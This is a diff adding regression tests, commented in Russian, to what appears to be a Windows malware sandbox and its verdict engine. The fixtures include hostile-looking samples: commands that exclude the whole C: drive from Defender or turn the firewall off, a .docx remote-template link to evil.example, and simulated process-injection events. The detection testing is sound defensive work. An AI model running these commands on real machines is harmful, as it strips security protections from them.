@@ -262,6 +262,10 @@ def small_tests():
             f.write("@echo hi\n")
         r = P.run(p, "tiny.bat", "script", 40)[0]
         check("скрипт в несколько байт запускается", r["stop"] == "exit" and not r["error"], r.get("error"))
+        P._cage["full"] = False                            # на каких-то ПК полная клетка не заработает: запасная обязана
+        r = P.run(p, "tiny.bat", "script", 40)[0]
+        P._cage["full"] = True
+        check("запасная клетка работает", r["stop"] == "exit" and not r["error"] and not box.last["container"], r.get("error"))
     for folder in ("System32", "SysWOW64"):
         p = os.path.join(os.environ["SystemRoot"], folder, "version.dll")
         r = P.run(p, "version.dll", "dll", 40, neighbours=False)[0]
@@ -271,6 +275,79 @@ def small_tests():
 
 def full_cage():
     return "POLYGON_LET" in os.environ or os.path.normcase(sys.executable).startswith(os.path.normcase(ROOT_DIR) + os.sep)
+
+
+def review_tests():
+    """Случаи из рецензии: на каждом движок раньше ошибался."""
+    import time
+    import zipfile
+    import polygon_open as O
+
+    def text(t):
+        c = J.Case()
+        J.judge_text(c, t)
+        return set(c.acts)
+    t0 = time.time()
+    bomb = '$x = "aaaaaaaa"\n$x ' + " ".join(f"-replace '{a}','{b * 20}'" for a, b in zip("abcdefghij", "bcdefghijk"))
+    J.text_layers(bomb.encode())
+    check("цепочка замен не съедает память", time.time() - t0 < 5)
+    check("папка сборки в исключениях — подозрительно, но не «опасно»", "AV_OFF" not in text("Add-MpPreference -ExclusionPath D:\\build\\out") and "AV_EXCL" in text("Add-MpPreference -ExclusionPath D:\\build\\out"))
+    check("исключение для всего диска — «опасно»", "AV_OFF" in text("Add-MpPreference -ExclusionPath 'C:\\'"))
+    check("чужой процесс с похожим именем — не антивирус", "AV_KILL" not in text("taskkill /f /im navplayer.exe"))
+    check("4000 пустых строк не прячут команду", "FW_OFF" in text("\n" * 9000 + "netsh advfirewall set allprofiles state off"))
+    check("установка в свою папку программ — обычная автозагрузка", not J.ODD_RE.search("C:\\Users\\User\\AppData\\Local\\Programs\\App\\app.exe"))
+    c = J.Case()
+    c.add("SIG_TRUSTED")
+    c.add("LOGON")
+    check("подпись не оправдывает подмену входа в Windows", c.verdict()[0] == "suspicious")
+    c = J.Case()
+    J.contents(c, "a.docx", [("template", "http://evil.example?x=.microsoft.com/t.dotm")], [], 0, lambda s: None)
+    check("чужой адрес под видом Microsoft", "TEMPLATE" in c.acts)
+    rep = {"events": [[0, "remote_write", "svchost.exe"], [0, "remote_thread", "svchost.exe"]], "repeats": {}}
+    c = J.Case()
+    J.assess(c, rep, {}, {}, [], "", "svchost.exe", False)
+    check("вирус с именем системной программы пойман на внедрении", "INJECT" in c.acts)
+    c = J.Case()
+    J.assess(c, {"events": [[0, "remote_write", "chrome_1.exe"], [0, "remote_thread", "chrome_1.exe"]], "repeats": {}}, {}, {}, [], "", "chrome#1.exe", False)
+    check("своя копия программы — не чужая", not c.acts)
+    pics = {f"c:\\users\\u\\downloads\\app\\{x}\\readme.txt": ("new", b"", "1", None) for x in ("en", "ru")}
+    c = J.Case()
+    J.assess(c, {"events": [], "repeats": {}}, {}, pics, [], "", "a.exe", False)
+    check("описания на двух языках — не записка вымогателя", "NOTE" not in c.acts)
+    with tempfile.TemporaryDirectory() as d:
+        p = os.path.join(d, "a.zip")
+        with zipfile.ZipFile(p, "w") as z:
+            for n, b in (("AUX.bat", "echo 1"), ("2_x.bat", "echo 2"), ("a/x.bat", "echo 3"), ("b/x.bat", "echo 4"), ("last.bat", "echo 5")):
+                z.writestr(n, b)
+        files = P.unpack(p, "a.zip", d)[1]
+        got = set()
+        for f in files:
+            with open(f, "rb") as h:
+                got.add(h.read())
+        check("странные и одинаковые имена в архиве ничего не прячут", len(got) == 5, [os.path.basename(f) for f in files])
+        rel = os.path.join(d, "t.docx")
+        with zipfile.ZipFile(rel, "w") as z:
+            z.writestr("word/_rels/settings.xml.rels", '<Relationships><Relationship Target="http://evil.example/t.dotm" Id="1" Type="http://x/attachedTemplate"/></Relationships>')
+        check("ссылка на шаблон при любом порядке записи", P.unpack(rel, "t.docx", d)[2] == [("template", "http://evil.example/t.dotm")])
+        base = os.path.join(d, "root", "filesys")
+        os.makedirs(base)
+        if subprocess.run(["cmd", "/c", "mklink", "/J", os.path.join(base, "c"), os.path.join(os.environ["SystemRoot"], "Media")], capture_output=True).returncode == 0:
+            try:
+                P.changes(os.path.join(d, "root"), {}, "")
+                bad = True
+            except OSError:
+                bad = False
+            os.rmdir(os.path.join(base, "c"))
+            check("подменённая папка прогона не читается", not bad)
+    b = bytearray(1536)
+    b[:8], b[30:34] = b"\xd0\xcf\x11\xe0\xa1\xb1\x1a\xe1", struct.pack("<HH", 9, 6)
+    struct.pack_into("<I", b, 68, 0)
+    t0 = time.time()
+    try:
+        O.ole(bytes(b))
+    except Exception:
+        pass
+    check("зацикленный документ не съедает память", time.time() - t0 < 3)
 
 
 def kit_tests():
@@ -357,6 +434,7 @@ if __name__ == "__main__":
     inside_tests()
     rule_tests()
     kit_tests()
+    review_tests()
     speed_tests()
     report_tests()
     box_tests()
